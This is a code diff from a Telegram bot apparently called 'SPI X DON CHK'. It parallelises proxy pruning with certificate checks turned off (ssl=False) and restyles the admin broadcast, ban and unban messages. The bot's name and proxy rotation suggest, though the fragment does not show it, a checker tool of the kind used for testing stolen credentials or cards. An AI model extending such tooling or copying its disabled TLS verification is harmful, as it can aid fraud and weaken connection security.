         await event.reply(premium_emoji("❌ No proxies to check."))
         return
-    status = await event.reply(premium_emoji("🔄 **Pruning dead proxies...**"), parse_mode='html')
+    status = await event.reply(premium_emoji("🔄 <b>Pruning dead proxies...</b>"), parse_mode='html')
     alive, dead = [], []
-    sem = asyncio.Semaphore(10)
-    async def _one(p):
+    timeout = aiohttp.ClientTimeout(total=15)
+    connector = aiohttp.TCPConnector(limit=40, ssl=False)
+    sem = asyncio.Semaphore(20)
+    async def _one(p, session):
         async with sem:
-            return p, await check_proxy(p)
-    for i in range(0, len(proxies), 10):
-        batch = proxies[i:i+10]
-        results = await asyncio.gather(*[_one(p) for p in batch], return_exceptions=True)
-        for item in results:
-            if isinstance(item, tuple):
-                p, res = item
-                if isinstance(res, dict) and res.get('alive'):
-                    alive.append(p)
+            return p, await check_proxy(p, session=session)
+    async with aiohttp.ClientSession(timeout=timeout, connector=connector) as session:
+        for i in range(0, len(proxies), 20):
+            batch = proxies[i:i+20]
+            results = await asyncio.gather(*[_one(p, session) for p in batch], return_exceptions=True)
+            for item in results:
+                if isinstance(item, tuple):
+                    p, res = item
+                    if isinstance(res, dict) and res.get('alive'):
+                        alive.append(p)
+                    else:
+                        dead.append(p)
                 else:
-                    dead.append(p)
-            else:
-                dead.append("?")
+                    dead.append("?")
+            try:
+                await status.edit(premium_emoji(f"""<b>🔄 PRUNING PROXIES</b>
+{D_TOP}
+<b>Checked</b> ➜ <code>{min(i+20, len(proxies))}/{len(proxies)}</code>
+<b>✅ Alive</b> ➜ <code>{len(alive)}</code>
+<b>❌ Dead</b>  ➜ <code>{len(dead)}</code>
+{D_BOT}"""), parse_mode='html')
+            except Exception:
+                pass
     if alive:
         write_lines(PROXY_FILE, alive)
     msg = f"""<b>✅ PROXIES PRUNED</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>✅ Alive kept:</b> <code>{len(alive)}</code>
-<b>❌ Dead removed:</b> <code>{len(dead)}</code>
-<b>📊 Now in list:</b> <code>{len(alive)}</code>"""
+{D_TOP}
+<b>✅ Alive kept</b>    ➜  <code>{len(alive)}</code>
+<b>❌ Dead removed</b>  ➜  <code>{len(dead)}</code>
+<b>📊 List now</b>      ➜  <code>{len(alive)}</code>
+{D_BOT}"""
     await status.edit(premium_emoji(msg), parse_mode='html')
 
 # ============================================================
@@ -1947,26 +2119,33 @@ async def notice_cmd(event):
     text = event.pattern_match.group(1).strip()
     users = get_all_users()
     sent = failed = 0
-    status = await event.reply(premium_emoji(f"📢 Sending to {len(users)} users..."))
+    status = await event.reply(premium_emoji(f"📢 <b>Sending to {len(users)} users...</b>"), parse_mode='html')
     for uid in users:
         try:
-            await bot.send_message(uid, premium_emoji(f"<b>📢 NOTICE</b>\n━━━━━━━━━━━━━━━━━━━━\n{text}"), parse_mode='html')
+            await bot.send_message(uid, premium_emoji(f"""<b>📢 NOTICE</b>
+{D_TOP}
+{text}
+{D_BOT}"""), parse_mode='html')
             sent += 1
             await asyncio.sleep(0.05)
         except FloodWaitError as e:
             await asyncio.sleep(e.seconds)
             try:
-                await bot.send_message(uid, premium_emoji(f"<b>📢 NOTICE</b>\n━━━━━━━━━━━━━━━━━━━━\n{text}"), parse_mode='html')
+                await bot.send_message(uid, premium_emoji(f"""<b>📢 NOTICE</b>
+{D_TOP}
+{text}
+{D_BOT}"""), parse_mode='html')
                 sent += 1
             except Exception:
                 failed += 1
         except Exception:
             failed += 1
     await status.edit(premium_emoji(f"""<b>📢 NOTICE SENT</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>✅ Sent:</b> <code>{sent}</code>
-<b>❌ Failed:</b> <code>{failed}</code>
-<b>📊 Total:</b> <code>{len(users)}</code>"""), parse_mode='html')
+{D_TOP}
+<b>✅ Sent</b>   ➜  <code>{sent}</code>
+<b>❌ Failed</b> ➜  <code>{failed}</code>
+<b>📊 Total</b>  ➜  <code>{len(users)}</code>
+{D_BOT}"""), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern=r'^/ban\s+(\d+)'))
 async def ban_cmd(event):
@@ -1974,9 +2153,9 @@ async def ban_cmd(event):
         return
     uid = int(event.pattern_match.group(1))
     if ban_user(uid):
-        await event.reply(premium_emoji(f"🚫 **Banned:** <code>{uid}</code>"), parse_mode='html')
+        await event.reply(premium_emoji(f"🚫 <b>Banned:</b> <code>{uid}</code>"), parse_mode='html')
     else:
-        await event.reply(premium_emoji(f"⚠️ Already banned: <code>{uid}</code>"), parse_mode='html')
+        await event.reply(premium_emoji(f"⚠️ <b>Already banned:</b> <code>{uid}</code>"), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern=r'^/unban\s+(\d+)'))
 async def unban_cmd(event):
@@ -1984,9 +2163,9 @@ async def unban_cmd(event):
         return
     uid = int(event.pattern_match.group(1))
     if unban_user(uid):
-        await event.reply(premium_emoji(f"✅ **Unbanned:** <code>{uid}</code>"), parse_mode='html')
+        await event.reply(premium_emoji(f"✅ <b>Unbanned:</b> <code>{uid}</code>"), parse_mode='html')
     else:
-        await event.reply(premium_emoji(f"⚠️ Not banned: <code>{uid}</code>"), parse_mode='html')
+        await event.reply(premium_emoji(f"⚠️ <b>Not banned:</b> <code>{uid}</code>"), parse_mode='html')
 
 # ============================================================
 # RUN
@@ -1994,6 +2173,6 @@ async def unban_cmd(event):
 
 if __name__ == '__main__':
     init_db()
-    _load_apis()  # seed config.json with default APIs
+    _load_apis()
     log.info("SPI X DON CHK bot starting...")
     bot.run_until_disconnected()
